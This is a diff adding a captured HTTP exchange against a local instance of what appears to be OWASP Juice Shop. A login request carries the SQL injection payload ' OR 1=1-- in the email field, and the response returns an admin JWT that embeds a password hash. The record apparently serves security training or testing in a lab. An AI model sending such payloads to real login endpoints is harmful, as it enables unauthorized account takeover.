@@ -1,0 +1,27 @@
+{
+ "request": {
+  "method": "POST",
+  "url": "http://localhost:8089/rest/user/login",
+  "headers": {
+   "Content-Type": "application/json"
+  },
+  "body": "{\"email\":\"' OR 1=1--\",\"password\":\"x\"}"
+ },
+ "response": {
+  "status": 200,
+  "headers": {
+   "Access-Control-Allow-Origin": "*",
+   "X-Content-Type-Options": "nosniff",
+   "X-Frame-Options": "SAMEORIGIN",
+   "Permissions-Policy": "payment=(self)",
+   "X-Recruiting": "/#/jobs",
+   "Content-Type": "application/json; charset=utf-8",
+   "Content-Length": "784",
+   "ETag": "W/\"310-YQviHJOrj5M0R6stySvJcZfdOEY\"",
+   "Vary": "Accept-Encoding",
+   "Date": "Wed, 16 Dec 2026 18:28:29 GMT",
+   "Connection": "close"
+  },
+  "body": "{\"authentication\":{\"token\":\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMi0xNiAxNToxNDo1Ny4xNDEgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMi0xNiAxNToxNDo1Ny4xNDEgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTc0NDU3MTB9.miBLyzf7PAaw2cEBu0xMRAofGfTiOKREILe9DdypCNWu897lbQBg4jbXllKbnG55ysrHBE4kt3rl7nN232IrrJU5WoBq92ZYTp_W5idCUQetKBfqICRJRYcS75kCOkcXu6gGLnRzS8_8YyjWuItZtwN36R1d-BhfpMMK-0E8Ito\",\"bid\":1,\"umail\":\"admin@juice-sh.op\"}}"
+ }
+}
